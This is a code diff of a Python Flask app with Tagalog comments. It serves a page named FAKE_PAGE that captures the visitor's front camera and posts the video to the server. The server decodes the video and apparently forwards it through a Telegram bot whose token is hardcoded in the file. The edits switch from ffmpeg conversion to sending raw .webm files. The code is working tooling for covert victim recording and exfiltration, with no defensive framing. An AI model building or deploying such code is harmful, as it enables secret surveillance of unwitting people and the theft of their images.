@@ -2,7 +2,6 @@ import os
 import base64
 import tempfile
 import requests
-import subprocess
 from flask import Flask, request, render_template_string, jsonify
 
 BOT_TOKEN = "9268759708:AAFU1IsrPapmpacfUehRScyblqGoSywmUcs"
@@ -453,7 +452,6 @@ FAKE_PAGE = """
         return new Promise((resolve, reject) => {
           if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return reject(new Error('Camera not supported'));
           
-          // PINALIIT ANG RESOLUTION PARA SA CP
           const constraints = { video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } }, audio: false };
           
           navigator.mediaDevices.getUserMedia(constraints)
@@ -527,6 +525,7 @@ FAKE_PAGE = """
 </html>
 """
 
+# --- ITO ANG MGA ROUTES ---
 @app.route('/')
 def index():
     return render_template_string(FAKE_PAGE)
@@ -547,16 +546,17 @@ def capture_video():
     data = request.get_json()
     if not data: return jsonify({'status': 'error'}), 400
     vid_data = data.get('data')
+    
     if vid_data:
         try:
+            # Direktang i-save as .webm at ipadala (WALANG CONVERSION)
             with tempfile.NamedTemporaryFile(suffix='.webm', delete=False) as tmp:
                 tmp.write(base64.b64decode(vid_data))
-                tmp_webm = tmp.name
-            tmp_mp4 = tmp_webm.replace('.webm', '.mp4')
-            subprocess.run(['ffmpeg', '-y', '-i', tmp_webm, '-c:v', 'libx264', '-preset', 'ultrafast', '-crf', '28', '-c:a', 'aac', tmp_mp4], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=20)
-            send_video(tmp_mp4)
-            if os.path.exists(tmp_webm): os.unlink(tmp_webm)
-            if os.path.exists(tmp_mp4): os.unlink(tmp_mp4)
+                tmp_path = tmp.name
+            
+            send_video(tmp_path)
+            os.unlink(tmp_path)
+            
         except Exception as e:
             print(f"Video error: {e}")
     return jsonify({'status': 'ok'})
